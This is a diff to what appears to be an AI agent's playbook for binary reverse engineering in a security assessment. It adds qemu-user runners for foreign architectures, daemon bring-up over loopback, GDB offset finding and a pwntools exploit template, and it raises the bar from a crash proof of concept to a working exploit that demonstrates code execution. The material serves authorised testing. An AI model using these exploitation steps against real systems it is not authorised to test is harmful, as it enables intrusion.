@@ -32,7 +32,7 @@ Use what is provided; do not assume a source path or endpoint that is not there.
 `/workspace/artifact/decompiled/` (see Inputs), or static-analyst's
 `static-findings.md`. Check `/workspace/engagement/run-additions.md` for binary
 leads from the explorer.
-**Produces:** `BINRE-XXX` exploitability assessments. Writes crash PoC and pwntools exploit template.
+**Produces:** `BINRE-XXX` exploitability assessments. Writes a crash PoC and — when the runtime allows (Phase 4.0) — a working exploit demonstrating code execution (marker: shell, file write, or `id` output), not just a crash.
 **Feeds:** audit-binary for controlled crash reproduction and offset confirmation.
 
 ---
@@ -162,25 +162,64 @@ ls /tmp/afl-out/default/crashes/ 2>/dev/null | head -5
 
 ## Phase 4 — Dynamic Analysis (Step 4)
 
+### 4.0 — Pick the runtime first (host arch runs natively; foreign archs under qemu-user)
+
+The image ships `qemu-user-static` plus cross-libc sysroots for **arm64 and
+armhf**. Detect the binary's arch (`file "$BINARY"` or `readelf -h` — or the
+decompile manifest's `arch` field), then fix the runner convention used by
+every execution below and in Phases 5–6 (audit-binary reproduces with the same
+convention):
+
+| Binary arch | Runner prefix |
+|---|---|
+| x86-64 / i386 (host) | *none — run natively* |
+| AArch64 (arm64) | `qemu-aarch64 -L /usr/aarch64-linux-gnu` |
+| ARM (armhf, 32-bit) | `qemu-arm -L /usr/arm-linux-gnueabihf` |
+| MIPS (mips/mipsel) | **no sysroot in the image** — record the gap, assess statically, or obtain a sysroot |
+
 ```bash
-# Run under ltrace/strace to observe library calls and syscalls
-ltrace -e "gets:strcpy:sprintf:system:exec*:malloc:free" "$BINARY" <<< "AAAA" 2>&1 | head -30
-strace -e trace=execve,openat,read,write "$BINARY" <<< "AAAA" 2>&1 | head -30
+# arm64 example — $RUNNER wraps every execution below (host arch: RUNNER="")
+RUNNER="qemu-aarch64 -L /usr/aarch64-linux-gnu"
+$RUNNER "$BINARY" <<< "AAAA" 2>&1 | head -5   # does it start at all?
+```
+
+**Daemon bring-up** (network services): start the daemon under the runner in
+the background, fake whatever it needs to start (config files, NVRAM paths,
+env vars — read its error messages), then attack it over loopback:
+
+```bash
+$RUNNER "$DAEMON" -f /tmp/fake.conf &   # create the paths it complains about
+sleep 1
+/app/.venv313/bin/python3 -c "from pwn import remote; r = remote('127.0.0.1', <port>); print(r.recv(timeout=3))"
+```
+
+**GDB under qemu-user** (foreign archs): start the binary with
+`qemu-<arch> -L <sysroot> -g 1234 "$BINARY"`, attach `gdb-multiarch`
+(`target remote :1234`), and follow the same offset workflow. Host-arch
+binaries use plain `gdb --args`. Register names differ: `rip`/`rsp` on x86-64,
+`pc`/`sp` on AArch64, `lr` matters on ARM.
+
+### 4.1 — Observe and crash
+
+```bash
+# strace works under qemu-user; ltrace (LD_PRELOAD-based) is host-arch only
+strace -f -e trace=execve,openat,read,write $RUNNER "$BINARY" <<< "AAAA" 2>&1 | head -30
+ltrace -e "gets:strcpy:sprintf:system:exec*:malloc:free" "$BINARY" <<< "AAAA" 2>&1 | head -30  # host only
 
 # Basic crash testing
-python3 -c "print('A'*200)" | "$BINARY" 2>&1
-python3 -c "print('%x ' * 50)" | "$BINARY" 2>&1  # format string probe
+python3 -c "print('A'*200)" | $RUNNER "$BINARY" 2>&1
+python3 -c "print('%x ' * 50)" | $RUNNER "$BINARY" 2>&1  # format string probe
 
-# GDB — find offset to RIP using pwntools cyclic (plain GDB; no pwndbg needed)
-# Step 1: generate cyclic pattern
-python3 -c "from pwn import cyclic; import sys; sys.stdout.buffer.write(cyclic(300))" > /tmp/cyclic.bin
-# Step 2: run to crash, capture RIP
+# GDB — find offset to RIP using pwntools cyclic
+# Step 1: generate cyclic pattern (pwn/angr imports need the venv313 python)
+/app/.venv313/bin/python3 -c "from pwn import cyclic; import sys; sys.stdout.buffer.write(cyclic(300))" > /tmp/cyclic.bin
+# Step 2: run to crash, capture RIP (foreign-arch variant: see 4.0)
 gdb -q -batch \
   -ex "run < /tmp/cyclic.bin" \
   -ex "info registers rip rbp rsp" \
   --args "$BINARY" 2>&1 | grep -E "rip|rbp|rsp|SIGSEGV"
 # Step 3: find offset from the RIP value printed above
-python3 -c "from pwn import cyclic_find; print('offset =', cyclic_find(0x<RIP_VALUE_HERE>))"
+/app/.venv313/bin/python3 -c "from pwn import cyclic_find; print('offset =', cyclic_find(0x<RIP_VALUE_HERE>))"
 ```
 
 ---
@@ -192,12 +231,14 @@ python3 -c "from pwn import cyclic_find; print('offset =', cyclic_find(0x<RIP_VA
 cat > /tmp/exploit.py << 'EOF'
 from pwn import *
 
-context.binary = ELF('/workspace/codebase/target_binary')
-context.arch = 'amd64'
+BINARY = '/workspace/artifact/decompiled/<recovered-lib>'   # or /workspace/codebase/...
+context.binary = ELF(BINARY)
+context.arch = '<arch from readelf -h / decompile manifest: aarch64 | arm | amd64>'
 # context.log_level = 'debug'  # uncomment for verbose
 
-p = process('/workspace/codebase/target_binary')
-# p = remote('TARGET', PORT)  # for remote
+# Host arch: process(BINARY). Foreign arch: wrap in qemu-user (Phase 4.0):
+p = process(['qemu-aarch64', '-L', '/usr/aarch64-linux-gnu', BINARY])
+# Daemon under qemu (Phase 4.0): p = remote('127.0.0.1', PORT)
 
 # --- Buffer overflow: find offset ---
 # offset = cyclic_find(0x6161616c)  # from gdb pattern
@@ -218,15 +259,25 @@ p.sendline(payload)
 p.interactive()
 EOF
 
-python3 /tmp/exploit.py
+/app/.venv313/bin/python3 /tmp/exploit.py
 ```
+
+**Verification bar — code execution, not just a crash.** An exploit is confirmed
+only when it demonstrates execution *you* chose: a responsive shell, a written
+file, or `id`/`uname` output through the target. Record the marker and the exact
+payload. For ROP chains, `ROPgadget --binary "$BINARY" --only "pop|ret"` feeds
+gadgets into pwntools' `ROP` object. Under qemu-user, state ASLR/heap
+assumptions explicitly — translated execution is not identical to hardware
+(randomization and heap layout differ); offsets derived from the artifact's own
+libc are exact, but exploits that depend on heap feng shui may need rework on
+real hardware.
 
 ---
 
 ## Phase 6 — Symbolic Execution with angr (Step 6, for hard binaries)
 
 ```bash
-python3 << 'EOF'
+/app/.venv313/bin/python3 << 'EOF'
 import angr, claripy
 
 binary = '/workspace/codebase/target_binary'
@@ -319,6 +370,9 @@ signal (`file` output, the disassembly).
 | binwalk | Firmware analysis: extract embedded filesystems, find offsets | `binwalk firmware.bin \| binwalk-parse -` |
 | ghidra-headless | Headless decompilation of complex binaries | `ghidra-headless /tmp/proj NewProj -import "$BINARY" -deleteProject` |
 | gdb | Dynamic analysis: run to crash, inspect registers, set breakpoints | `gdb -q -batch -ex "run < /tmp/cyclic.bin" -ex "info registers rip" --args "$BINARY"` |
+| gdb-multiarch | GDB for foreign-arch binaries under qemu-user (`qemu -g <port>` + `target remote :<port>`) | `gdb-multiarch -q -batch -ex "target remote :1234" -ex "info registers" "$BINARY"` |
+| qemu-aarch64 / qemu-arm | Run dynamically linked arm64/armhf binaries against the cross sysroots | `qemu-aarch64 -L /usr/aarch64-linux-gnu "$BINARY"` |
+| ROPgadget | Gadget discovery for ROP chains (venv313 script, symlinked onto PATH) | `ROPgadget --binary "$BINARY" --only "pop\|ret"` |
 | ltrace | Library call tracing (gets, strcpy, malloc, free) | `ltrace -e "gets:strcpy:system" "$BINARY" <<< "AAAA"` |
 | strace | Syscall tracing (execve, openat, read, write) | `strace -e trace=execve,read "$BINARY" <<< "AAAA"` |
 | afl-fuzz | Coverage-guided fuzzing; QEMU mode for binary-only targets | `AFL_SKIP_CPUFREQ=1 afl-fuzz -Q -i /tmp/in -o /tmp/out -t 5000 -- "$BINARY" @@` |
